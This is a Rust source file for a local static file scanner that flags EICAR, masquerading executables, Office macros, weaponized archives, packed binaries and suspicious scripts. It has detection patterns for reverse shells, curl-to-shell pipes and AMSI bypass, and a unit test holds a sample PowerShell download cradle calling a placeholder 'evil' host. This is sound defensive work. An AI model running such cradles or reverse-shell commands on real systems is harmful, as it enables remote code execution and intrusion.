@@ -1,0 +1,787 @@
+use anyhow::Result;
+use serde::{Deserialize, Serialize};
+use std::collections::BTreeSet;
+use std::fs::File;
+use std::io::{Read, Seek, SeekFrom};
+use std::path::Path;
+use std::sync::{OnceLock, RwLock};
+
+static GLOBAL_RULES: OnceLock<RwLock<Vec<StaticRule>>> = OnceLock::new();
+
+fn rules_store() -> &'static RwLock<Vec<StaticRule>> {
+    GLOBAL_RULES.get_or_init(|| RwLock::new(Vec::new()))
+}
+
+pub(crate) fn init_global_rules(path: &str) -> Result<usize> {
+    let trimmed = path.trim();
+    if trimmed.is_empty() {
+        return Ok(0);
+    }
+    let rules = load_static_rules(Path::new(trimmed))?;
+    let count = rules.len();
+    if let Ok(mut guard) = rules_store().write() {
+        *guard = rules;
+    }
+    Ok(count)
+}
+
+pub(crate) fn inspect_file_with_global_rules(path: &Path) -> StaticAnalysis {
+    let rules = rules_store()
+        .read()
+        .map(|g| g.clone())
+        .unwrap_or_default();
+    inspect_file(path, &rules)
+}
+
+/// Maximum bytes read from the beginning of a file for local static inspection.
+pub(crate) const MAX_INSPECT_BYTES: usize = 512 * 1024;
+/// Maximum bytes read from the end of a large file (e.g. ZIP Central Directory).
+pub(crate) const TAIL_INSPECT_BYTES: usize = 64 * 1024;
+
+/// Built-in EICAR standard anti-virus test string (split to avoid tripping host AV on source).
+const EICAR_PART_A: &[u8] = b"X5O!P%@AP[4\\PZX54(P^)7CC)7}$";
+const EICAR_PART_B: &[u8] = b"EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*";
+
+#[derive(Debug, Clone, Deserialize, Serialize)]
+pub(crate) struct StaticRule {
+    pub id: String,
+    pub name: String,
+    #[serde(default = "default_custom_rule_id")]
+    pub rule_id: String,
+    #[serde(default = "default_severity")]
+    pub severity: String,
+    #[serde(default)]
+    pub mitre_id: String,
+    #[serde(default)]
+    pub extensions: Vec<String>,
+    #[serde(default)]
+    pub any_strings: Vec<String>,
+    #[serde(default)]
+    pub all_strings: Vec<String>,
+    #[serde(default)]
+    pub hex_patterns: Vec<String>,
+}
+
+fn default_custom_rule_id() -> String {
+    "100025".to_string()
+}
+
+fn default_severity() -> String {
+    "high".to_string()
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize, PartialEq, Eq)]
+pub(crate) struct StaticFinding {
+    pub rule_id: String,
+    pub name: String,
+    pub category: String,
+    pub severity: String,
+    pub mitre_id: String,
+    pub detail: String,
+    pub score: u32,
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub(crate) struct StaticAnalysis {
+    pub verdict: String,
+    pub score: u32,
+    pub file_magic: String,
+    pub entropy: f64,
+    pub top_rule_id: Option<String>,
+    pub top_rule_level: Option<u32>,
+    pub top_description: Option<String>,
+    pub mitre_ids: Vec<String>,
+    pub findings: Vec<StaticFinding>,
+}
+
+impl StaticAnalysis {
+    pub(crate) fn clean(file_magic: String, entropy: f64) -> Self {
+        Self {
+            verdict: "clean".to_string(),
+            score: 0,
+            file_magic,
+            entropy,
+            top_rule_id: None,
+            top_rule_level: None,
+            top_description: None,
+            mitre_ids: Vec::new(),
+            findings: Vec::new(),
+        }
+    }
+
+    pub(crate) fn is_clean(&self) -> bool {
+        self.findings.is_empty()
+    }
+}
+
+/// Load custom static rules from a JSON file (either a JSON array of rules or `{"rules": [...]}`).
+pub(crate) fn load_static_rules(path: &Path) -> Result<Vec<StaticRule>> {
+    let raw = std::fs::read_to_string(path)?;
+    let trimmed = raw.trim();
+    if trimmed.is_empty() {
+        return Ok(Vec::new());
+    }
+    let val: serde_json::Value = serde_json::from_str(trimmed)?;
+    if val.is_array() {
+        let rules: Vec<StaticRule> = serde_json::from_value(val)?;
+        return Ok(rules);
+    }
+    if let Some(arr) = val.get("rules") {
+        let rules: Vec<StaticRule> = serde_json::from_value(arr.clone())?;
+        return Ok(rules);
+    }
+    anyhow::bail!("static rules JSON must be an array or an object with a 'rules' array");
+}
+
+fn read_bounded_slices(path: &Path) -> Result<(Vec<u8>, Vec<u8>, u64)> {
+    let mut file = File::open(path)?;
+    let total_len = file.metadata()?.len();
+
+    let head_len = (total_len as usize).min(MAX_INSPECT_BYTES);
+    let mut head = vec![0u8; head_len];
+    if head_len > 0 {
+        file.read_exact(&mut head)?;
+    }
+
+    let mut tail = Vec::new();
+    if total_len as usize > MAX_INSPECT_BYTES {
+        let tail_len = (total_len as usize).min(TAIL_INSPECT_BYTES);
+        let seek_pos = total_len.saturating_sub(tail_len as u64);
+        if file.seek(SeekFrom::Start(seek_pos)).is_ok() {
+            tail.resize(tail_len, 0);
+            if file.read_exact(&mut tail).is_err() {
+                tail.clear();
+            }
+        }
+    }
+
+    Ok((head, tail, total_len))
+}
+
+pub(crate) fn detect_magic(buf: &[u8]) -> &'static str {
+    if buf.len() >= 2 && &buf[..2] == b"MZ" {
+        if buf.len() >= 64 {
+            let pe_off = u32::from_le_bytes([buf[60], buf[61], buf[62], buf[63]]) as usize;
+            if pe_off + 4 <= buf.len() && &buf[pe_off..pe_off + 4] == b"PE\0\0" {
+                return "pe";
+            }
+        }
+        return "pe_dos";
+    }
+    if buf.len() >= 4 && &buf[..4] == b"\x7fELF" {
+        return "elf";
+    }
+    if buf.len() >= 4
+        && matches!(
+            &buf[..4],
+            b"\xFE\xED\xFA\xCE"
+                | b"\xFE\xED\xFA\xCF"
+                | b"\xCE\xFA\xED\xFE"
+                | b"\xCF\xFA\xED\xFE"
+                | b"\xCA\xFE\xBA\xBE"
+        )
+    {
+        return "macho";
+    }
+    if buf.len() >= 4 && &buf[..4] == b"PK\x03\x04" {
+        return "zip";
+    }
+    if buf.len() >= 8 && &buf[..8] == b"\xD0\xCF\x11\xE0\xA1\xB1\x1A\xE1" {
+        return "ole2";
+    }
+    if buf.len() >= 5 && &buf[..5] == b"%PDF-" {
+        return "pdf";
+    }
+    if buf.len() >= 2 && &buf[..2] == b"#!" {
+        return "script_shebang";
+    }
+    "unknown"
+}
+
+pub(crate) fn shannon_entropy(buf: &[u8]) -> f64 {
+    if buf.is_empty() {
+        return 0.0;
+    }
+    let mut counts = [0u64; 256];
+    for &b in buf {
+        counts[b as usize] += 1;
+    }
+    let len = buf.len() as f64;
+    let mut ent = 0.0;
+    for &c in &counts {
+        if c > 0 {
+            let p = c as f64 / len;
+            ent -= p * p.log2();
+        }
+    }
+    (ent * 1000.0).round() / 1000.0
+}
+
+fn contains_subslice(haystack: &[u8], needle: &[u8]) -> bool {
+    if needle.is_empty() || needle.len() > haystack.len() {
+        return false;
+    }
+    haystack.windows(needle.len()).any(|w| w == needle)
+}
+
+fn contains_ascii_case_insensitive(haystack: &[u8], needle: &str) -> bool {
+    let nb = needle.as_bytes();
+    if nb.is_empty() || nb.len() > haystack.len() {
+        return false;
+    }
+    haystack
+        .windows(nb.len())
+        .any(|w| w.eq_ignore_ascii_case(nb))
+}
+
+fn contains_utf16le_ascii_ci(haystack: &[u8], needle: &str) -> bool {
+    let nb = needle.as_bytes();
+    let needed = nb.len() * 2;
+    if nb.is_empty() || needed > haystack.len() {
+        return false;
+    }
+    haystack.windows(needed).any(|w| {
+        nb.iter().enumerate().all(|(i, &c)| {
+            w[i * 2].eq_ignore_ascii_case(&c) && w[i * 2 + 1] == 0
+        })
+    })
+}
+
+fn decode_hex_pattern(pattern: &str) -> Option<Vec<u8>> {
+    let clean: String = pattern.chars().filter(|c| !c.is_whitespace()).collect();
+    if clean.is_empty() || clean.len() % 2 != 0 {
+        return None;
+    }
+    hex::decode(clean).ok()
+}
+
+/// Extract member filenames from ZIP Local File Headers (`PK\x03\x04`) and
+/// Central Directory Headers (`PK\x01\x02`) without decompressing any payload.
+pub(crate) fn extract_zip_member_names(head: &[u8], tail: &[u8]) -> Vec<String> {
+    let mut names = BTreeSet::new();
+
+    // Parse Local File Headers in head
+    let mut i = 0;
+    while i + 30 <= head.len() {
+        if &head[i..i + 4] == b"PK\x03\x04" {
+            let name_len = u16::from_le_bytes([head[i + 26], head[i + 27]]) as usize;
+            let extra_len = u16::from_le_bytes([head[i + 28], head[i + 29]]) as usize;
+            let name_start = i + 30;
+            let name_end = name_start + name_len;
+            if name_len > 0 && name_len <= 512 && name_end <= head.len() {
+                if let Ok(name) = std::str::from_utf8(&head[name_start..name_end]) {
+                    names.insert(name.to_string());
+                }
+                i = (name_end + extra_len).min(head.len());
+                continue;
+            }
+        }
+        i += 1;
+    }
+
+    // Parse Central Directory Headers in head and tail
+    for slice in [head, tail] {
+        let mut j = 0;
+        while j + 46 <= slice.len() {
+            if &slice[j..j + 4] == b"PK\x01\x02" {
+                let name_len = u16::from_le_bytes([slice[j + 28], slice[j + 29]]) as usize;
+                let extra_len = u16::from_le_bytes([slice[j + 30], slice[j + 31]]) as usize;
+                let comment_len = u16::from_le_bytes([slice[j + 32], slice[j + 33]]) as usize;
+                let name_start = j + 46;
+                let name_end = name_start + name_len;
+                if name_len > 0 && name_len <= 512 && name_end <= slice.len() {
+                    if let Ok(name) = std::str::from_utf8(&slice[name_start..name_end]) {
+                        names.insert(name.to_string());
+                    }
+                    j = (name_end + extra_len + comment_len).min(slice.len());
+                    continue;
+                }
+            }
+            j += 1;
+        }
+    }
+
+    names.into_iter().collect()
+}
+
+fn extension_lower(path: &Path) -> String {
+    path.extension()
+        .and_then(|e| e.to_str())
+        .map(|e| format!(".{}", e.to_ascii_lowercase()))
+        .unwrap_or_default()
+}
+
+fn severity_to_score(sev: &str) -> u32 {
+    match sev.to_ascii_lowercase().as_str() {
+        "critical" => 95,
+        "high" => 75,
+        "medium" => 45,
+        "low" => 25,
+        _ => 50,
+    }
+}
+
+fn severity_to_rule_level(sev: &str) -> u32 {
+    match sev.to_ascii_lowercase().as_str() {
+        "critical" => 12,
+        "high" => 10,
+        "medium" => 7,
+        _ => 6,
+    }
+}
+
+/// Inspect a file locally using built-in static heuristics plus optional custom rules.
+pub(crate) fn inspect_file(path: &Path, custom_rules: &[StaticRule]) -> StaticAnalysis {
+    let (head, tail, total_len) = match read_bounded_slices(path) {
+        Ok(v) => v,
+        Err(_) => return StaticAnalysis::clean("unreadable".to_string(), 0.0),
+    };
+    inspect_bytes(path, &head, &tail, total_len, custom_rules)
+}
+
+pub(crate) fn inspect_bytes(
+    path: &Path,
+    head: &[u8],
+    tail: &[u8],
+    total_len: u64,
+    custom_rules: &[StaticRule],
+) -> StaticAnalysis {
+    let magic = detect_magic(head);
+    let entropy = shannon_entropy(head);
+    let ext = extension_lower(path);
+    let mut findings: Vec<StaticFinding> = Vec::new();
+
+    // 1. Built-in EICAR test signature (Rule 100020)
+    let mut eicar_sig = Vec::with_capacity(EICAR_PART_A.len() + EICAR_PART_B.len());
+    eicar_sig.extend_from_slice(EICAR_PART_A);
+    eicar_sig.extend_from_slice(EICAR_PART_B);
+    if contains_subslice(head, &eicar_sig) || contains_subslice(tail, &eicar_sig) {
+        findings.push(StaticFinding {
+            rule_id: "100020".to_string(),
+            name: "eicar_test_signature".to_string(),
+            category: "signature".to_string(),
+            severity: "critical".to_string(),
+            mitre_id: "T1204.002".to_string(),
+            detail: "Standard EICAR anti-virus test signature matched locally".to_string(),
+            score: 100,
+        });
+    }
+
+    // 2. Magic-byte vs extension masquerading (Rule 100021, T1036.007)
+    const PASSIVE_DOC_OR_MEDIA_EXTS: &[&str] = &[
+        ".pdf", ".doc", ".docx", ".xls", ".xlsx", ".ppt", ".pptx",
+        ".jpg", ".jpeg", ".png", ".gif", ".bmp", ".webp", ".ico",
+        ".mp3", ".mp4", ".wav", ".avi", ".mov", ".txt", ".csv", ".rtf",
+    ];
+    let is_executable_magic = matches!(magic, "pe" | "pe_dos" | "elf" | "macho" | "script_shebang");
+    if is_executable_magic && PASSIVE_DOC_OR_MEDIA_EXTS.contains(&ext.as_str()) {
+        findings.push(StaticFinding {
+            rule_id: "100021".to_string(),
+            name: "magic_extension_masquerading".to_string(),
+            category: "masquerading".to_string(),
+            severity: "high".to_string(),
+            mitre_id: "T1036.007".to_string(),
+            detail: format!("File claims extension '{}' but header magic is '{}'", ext, magic),
+            score: 80,
+        });
+    }
+
+    // 3. Archive / Office macro & weaponized container inspection (Rule 100022)
+    if magic == "zip" {
+        let members = extract_zip_member_names(head, tail);
+        let mut macro_hits = Vec::new();
+        let mut dangerous_members = Vec::new();
+
+        const DANGEROUS_INNER_EXTS: &[&str] = &[
+            ".exe", ".dll", ".scr", ".pif", ".bat", ".cmd", ".ps1", ".psm1",
+            ".vbs", ".vbe", ".js", ".jse", ".hta", ".wsf", ".wsh", ".lnk",
+            ".msi", ".cpl", ".iso", ".img",
+        ];
+
+        for m in &members {
+            let ml = m.to_ascii_lowercase().replace('\\', "/");
+            if ml.ends_with("vbaproject.bin")
+                || ml.ends_with("vbadata.xml")
+                || ml.contains("/macros/")
+                || ml.starts_with("macros/")
+            {
+                macro_hits.push(m.clone());
+            } else if DANGEROUS_INNER_EXTS.iter().any(|e| ml.ends_with(e)) {
+                dangerous_members.push(m.clone());
+            }
+        }
+
+        if !macro_hits.is_empty() {
+            findings.push(StaticFinding {
+                rule_id: "100022".to_string(),
+                name: "ooxml_vba_macro".to_string(),
+                category: "macro".to_string(),
+                severity: "high".to_string(),
+                mitre_id: "T1566.001".to_string(),
+                detail: format!("Office ZIP container includes VBA macro stream: {}", macro_hits.join(", ")),
+                score: 70,
+            });
+        }
+        if !dangerous_members.is_empty() {
+            let sample: Vec<String> = dangerous_members.into_iter().take(5).collect();
+            findings.push(StaticFinding {
+                rule_id: "100022".to_string(),
+                name: "weaponized_archive_member".to_string(),
+                category: "archive".to_string(),
+                severity: "high".to_string(),
+                mitre_id: "T1204.002".to_string(),
+                detail: format!("Archive contains executable/script payload(s): {}", sample.join(", ")),
+                score: 75,
+            });
+        }
+    } else if magic == "ole2" {
+        let has_vba = contains_ascii_case_insensitive(head, "_vba_project")
+            || contains_utf16le_ascii_ci(head, "_vba_project")
+            || contains_utf16le_ascii_ci(head, "vba");
+        let has_auto = [
+            "autoopen",
+            "autoexec",
+            "document_open",
+            "workbook_open",
+            "auto_open",
+        ]
+        .iter()
+        .any(|m| contains_ascii_case_insensitive(head, m) || contains_utf16le_ascii_ci(head, m));
+        if has_vba && has_auto {
+            findings.push(StaticFinding {
+                rule_id: "100022".to_string(),
+                name: "ole2_autoexec_vba_macro".to_string(),
+                category: "macro".to_string(),
+                severity: "high".to_string(),
+                mitre_id: "T1566.001".to_string(),
+                detail: "Legacy OLE2 Office document contains VBA macro with AutoOpen/AutoExec trigger".to_string(),
+                score: 75,
+            });
+        }
+    }
+
+    // 4. High-signal malicious script patterns (Rule 100023)
+    const SCRIPT_EXTS: &[&str] = &[
+        ".ps1", ".psm1", ".bat", ".cmd", ".sh", ".bash",
+        ".vbs", ".vbe", ".js", ".jse", ".hta", ".wsf", ".py",
+    ];
+    let is_script = magic == "script_shebang" || SCRIPT_EXTS.contains(&ext.as_str());
+    if is_script {
+        let lower_text = String::from_utf8_lossy(head).to_ascii_lowercase();
+
+        // PowerShell download cradle / encoded execution / AMSI bypass
+        let ps_encoded = lower_text.contains("-encodedcommand")
+            || lower_text.contains(" -enc ")
+            || lower_text.contains("frombase64string");
+        let ps_exec = lower_text.contains("invoke-expression")
+            || lower_text.contains("iex(")
+            || lower_text.contains("iex ")
+            || lower_text.contains("downloadstring")
+            || lower_text.contains("net.webclient")
+            || lower_text.contains("-windowstyle hidden")
+            || lower_text.contains("-w hidden");
+        let ps_amsi = lower_text.contains("amsiutils") || lower_text.contains("amsiinitfailed");
+        if ps_amsi || (ps_encoded && ps_exec) {
+            findings.push(StaticFinding {
+                rule_id: "100023".to_string(),
+                name: "suspicious_powershell_script".to_string(),
+                category: "script".to_string(),
+                severity: "high".to_string(),
+                mitre_id: "T1059.001".to_string(),
+                detail: if ps_amsi {
+                    "PowerShell script contains AMSI bypass indicator".to_string()
+                } else {
+                    "PowerShell script combines encoded payload with download/IEX execution".to_string()
+                },
+                score: 75,
+            });
+        }
+
+        // Shell download-and-execute or reverse shell
+        let sh_pipe = (lower_text.contains("curl ") || lower_text.contains("wget "))
+            && (lower_text.contains("| sh")
+                || lower_text.contains("| bash")
+                || lower_text.contains("| /bin/sh")
+                || lower_text.contains("| /bin/bash"));
+        let sh_revshell = lower_text.contains("/dev/tcp/")
+            || ((lower_text.contains("nc ") || lower_text.contains("ncat "))
+                && lower_text.contains(" -e /bin/"));
+        if sh_pipe || sh_revshell {
+            findings.push(StaticFinding {
+                rule_id: "100023".to_string(),
+                name: "suspicious_shell_script".to_string(),
+                category: "script".to_string(),
+                severity: "high".to_string(),
+                mitre_id: "T1059.004".to_string(),
+                detail: if sh_revshell {
+                    "Shell script contains interactive reverse-shell construct".to_string()
+                } else {
+                    "Shell script pipes remote download directly into shell interpreter".to_string()
+                },
+                score: 75,
+            });
+        }
+
+        // VBS / JS / HTA dropper indicators
+        let wsh = lower_text.contains("wscript.shell") || lower_text.contains("activexobject");
+        let wsh_payload = lower_text.contains("xmlhttp")
+            || lower_text.contains("adodb.stream")
+            || lower_text.contains("powershell")
+            || lower_text.contains("cmd.exe");
+        let mshta_remote = lower_text.contains("mshta http://") || lower_text.contains("mshta https://");
+        if mshta_remote || (wsh && wsh_payload) {
+            findings.push(StaticFinding {
+                rule_id: "100023".to_string(),
+                name: "suspicious_script_dropper".to_string(),
+                category: "script".to_string(),
+                severity: "high".to_string(),
+                mitre_id: "T1059.005".to_string(),
+                detail: "Script combines WScript/ActiveX host with download or command execution".to_string(),
+                score: 70,
+            });
+        }
+    }
+
+    // 5. High-entropy packed executable advisory (Rule 100024, T1027.002)
+    if matches!(magic, "pe" | "elf" | "macho") && total_len >= 4096 && entropy >= 7.2 {
+        findings.push(StaticFinding {
+            rule_id: "100024".to_string(),
+            name: "high_entropy_packed_binary".to_string(),
+            category: "packing".to_string(),
+            severity: "medium".to_string(),
+            mitre_id: "T1027.002".to_string(),
+            detail: format!("Executable ({}) exhibits high Shannon entropy ({:.2} bits/byte)", magic, entropy),
+            score: 30,
+        });
+    }
+
+    // 6. External custom static rules (--static-rules)
+    for rule in custom_rules {
+        if !rule.extensions.is_empty()
+            && !rule
+                .extensions
+                .iter()
+                .any(|e| e.eq_ignore_ascii_case(&ext))
+        {
+            continue;
+        }
+        let has_conditions =
+            !rule.any_strings.is_empty() || !rule.all_strings.is_empty() || !rule.hex_patterns.is_empty();
+        if !has_conditions {
+            continue;
+        }
+        let all_ok = rule.all_strings.iter().all(|s| {
+            contains_ascii_case_insensitive(head, s) || contains_ascii_case_insensitive(tail, s)
+        });
+        if !all_ok {
+            continue;
+        }
+        let any_ok = rule.any_strings.is_empty()
+            || rule.any_strings.iter().any(|s| {
+                contains_ascii_case_insensitive(head, s) || contains_ascii_case_insensitive(tail, s)
+            });
+        if !any_ok {
+            continue;
+        }
+        let hex_ok = rule.hex_patterns.iter().all(|hp| {
+            decode_hex_pattern(hp)
+                .map(|bytes| contains_subslice(head, &bytes) || contains_subslice(tail, &bytes))
+                .unwrap_or(false)
+        });
+        if !hex_ok {
+            continue;
+        }
+
+        findings.push(StaticFinding {
+            rule_id: rule.rule_id.clone(),
+            name: rule.id.clone(),
+            category: "custom_rule".to_string(),
+            severity: rule.severity.to_ascii_lowercase(),
+            mitre_id: rule.mitre_id.clone(),
+            detail: format!("Matched custom static rule '{}'", rule.name),
+            score: severity_to_score(&rule.severity),
+        });
+    }
+
+    if findings.is_empty() {
+        return StaticAnalysis::clean(magic.to_string(), entropy);
+    }
+
+    let total_score = findings
+        .iter()
+        .map(|f| f.score)
+        .fold(0u32, |acc, s| acc.saturating_add(s))
+        .min(100);
+
+    let verdict = if total_score >= 85 {
+        "malicious"
+    } else if total_score >= 50 {
+        "suspicious"
+    } else {
+        "advisory"
+    };
+
+    let top = findings
+        .iter()
+        .max_by_key(|f| f.score)
+        .expect("findings non-empty");
+
+    let mitre_ids: Vec<String> = findings
+        .iter()
+        .filter(|f| !f.mitre_id.is_empty())
+        .map(|f| f.mitre_id.clone())
+        .collect::<BTreeSet<_>>()
+        .into_iter()
+        .collect();
+
+    StaticAnalysis {
+        verdict: verdict.to_string(),
+        score: total_score,
+        file_magic: magic.to_string(),
+        entropy,
+        top_rule_id: Some(top.rule_id.clone()),
+        top_rule_level: Some(severity_to_rule_level(&top.severity)),
+        top_description: Some(format!("Local static detection: {} ({})", top.name, top.detail)),
+        mitre_ids,
+        findings,
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use std::path::PathBuf;
+
+    fn make_minimal_zip(entries: &[(&str, &[u8])]) -> Vec<u8> {
+        let mut out = Vec::new();
+        for (name, data) in entries {
+            let nb = name.as_bytes();
+            out.extend_from_slice(b"PK\x03\x04");
+            out.extend_from_slice(&20u16.to_le_bytes()); // version
+            out.extend_from_slice(&0u16.to_le_bytes()); // flags
+            out.extend_from_slice(&0u16.to_le_bytes()); // compression (stored)
+            out.extend_from_slice(&0u16.to_le_bytes()); // mod time
+            out.extend_from_slice(&0u16.to_le_bytes()); // mod date
+            out.extend_from_slice(&0u32.to_le_bytes()); // crc32
+            out.extend_from_slice(&(data.len() as u32).to_le_bytes()); // comp size
+            out.extend_from_slice(&(data.len() as u32).to_le_bytes()); // uncomp size
+            out.extend_from_slice(&(nb.len() as u16).to_le_bytes()); // name len
+            out.extend_from_slice(&0u16.to_le_bytes()); // extra len
+            out.extend_from_slice(nb);
+            out.extend_from_slice(data);
+        }
+        out
+    }
+
+    #[test]
+    fn detects_eicar_locally_without_vt() {
+        let mut payload = Vec::new();
+        payload.extend_from_slice(EICAR_PART_A);
+        payload.extend_from_slice(EICAR_PART_B);
+        let res = inspect_bytes(Path::new("/home/user/Downloads/eicar.com"), &payload, &[], payload.len() as u64, &[]);
+        assert_eq!(res.verdict, "malicious");
+        assert_eq!(res.score, 100);
+        assert_eq!(res.top_rule_id.as_deref(), Some("100020"));
+        assert_eq!(res.top_rule_level, Some(12));
+    }
+
+    #[test]
+    fn detects_pe_masquerading_as_pdf() {
+        let mut buf = vec![0u8; 128];
+        buf[0..2].copy_from_slice(b"MZ");
+        buf[60..64].copy_from_slice(&64u32.to_le_bytes());
+        buf[64..68].copy_from_slice(b"PE\0\0");
+        let res = inspect_bytes(Path::new("/home/user/Downloads/invoice.pdf"), &buf, &[], buf.len() as u64, &[]);
+        assert_eq!(res.file_magic, "pe");
+        assert_eq!(res.verdict, "suspicious");
+        assert_eq!(res.top_rule_id.as_deref(), Some("100021"));
+        assert!(res.mitre_ids.contains(&"T1036.007".to_string()));
+    }
+
+    #[test]
+    fn detects_ooxml_vba_macro_and_weaponized_zip() {
+        let zip_bytes = make_minimal_zip(&[
+            ("word/document.xml", b"<doc/>"),
+            ("word/vbaProject.bin", b"VBA"),
+            ("payload.exe", b"MZ"),
+        ]);
+        let res = inspect_bytes(Path::new("/home/user/Downloads/report.docm"), &zip_bytes, &[], zip_bytes.len() as u64, &[]);
+        assert_eq!(res.file_magic, "zip");
+        assert_eq!(res.verdict, "malicious");
+        assert!(res.findings.iter().any(|f| f.name == "ooxml_vba_macro"));
+        assert!(res.findings.iter().any(|f| f.name == "weaponized_archive_member"));
+    }
+
+    #[test]
+    fn detects_powershell_and_shell_scripts_without_fp_on_benign() {
+        let evil_ps = b"powershell -WindowStyle Hidden -EncodedCommand SQBFAFgA; Invoke-Expression (New-Object Net.WebClient).DownloadString('http://evil/x')";
+        let res_ps = inspect_bytes(Path::new("/tmp/dropper.ps1"), evil_ps, &[], evil_ps.len() as u64, &[]);
+        assert_eq!(res_ps.verdict, "suspicious");
+        assert_eq!(res_ps.top_rule_id.as_deref(), Some("100023"));
+        assert!(res_ps.mitre_ids.contains(&"T1059.001".to_string()));
+
+        let benign_sh = b"#!/bin/bash\necho 'hello world'\nls -la /home\n";
+        let res_ok = inspect_bytes(Path::new("/home/user/hello.sh"), benign_sh, &[], benign_sh.len() as u64, &[]);
+        assert!(res_ok.is_clean());
+        assert_eq!(res_ok.verdict, "clean");
+    }
+
+    #[test]
+    fn detects_packed_high_entropy_elf_as_advisory() {
+        let mut elf = vec![0u8; 8192];
+        elf[0..4].copy_from_slice(b"\x7fELF");
+        // Deterministic pseudo-random byte sequence with near-8.0 entropy
+        let mut x: u32 = 0x1234_5678;
+        for b in &mut elf[4..] {
+            x ^= x << 13;
+            x ^= x >> 17;
+            x ^= x << 5;
+            *b = (x & 0xff) as u8;
+        }
+        let res = inspect_bytes(Path::new("/home/user/Downloads/packed.bin"), &elf, &[], elf.len() as u64, &[]);
+        assert_eq!(res.file_magic, "elf");
+        assert!(res.entropy >= 7.2);
+        assert_eq!(res.verdict, "advisory");
+        assert_eq!(res.top_rule_id.as_deref(), Some("100024"));
+    }
+
+    #[test]
+    fn evaluates_custom_static_rules_file() {
+        let dir = Path::new(env!("CARGO_MANIFEST_DIR")).join("target/soar-test-static-rules");
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&dir).unwrap();
+        let rules_path: PathBuf = dir.join("rules.json");
+        std::fs::write(
+            &rules_path,
+            r#"{
+              "rules": [
+                {
+                  "id": "custom_beacon_marker",
+                  "name": "Internal Lab Beacon Marker",
+                  "rule_id": "100029",
+                  "severity": "critical",
+                  "mitre_id": "T1055",
+                  "extensions": [".bin"],
+                  "all_strings": ["ReflectiveLoader", "str8_lab"],
+                  "hex_patterns": ["de ad be ef"]
+                }
+              ]
+            }"#,
+        )
+        .unwrap();
+
+        let rules = load_static_rules(&rules_path).unwrap();
+        assert_eq!(rules.len(), 1);
+        let sample = b"\xde\xad\xbe\xef something ReflectiveLoader and str8_lab";
+        let res = inspect_bytes(Path::new("/home/user/Downloads/test.bin"), sample, &[], sample.len() as u64, &rules);
+        assert_eq!(res.verdict, "malicious");
+        assert_eq!(res.top_rule_id.as_deref(), Some("100029"));
+        assert!(res.mitre_ids.contains(&"T1055".to_string()));
+
+        // Wrong extension must not match
+        let res_skip = inspect_bytes(Path::new("/home/user/Downloads/test.txt"), sample, &[], sample.len() as u64, &rules);
+        assert!(res_skip.is_clean());
+
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+}
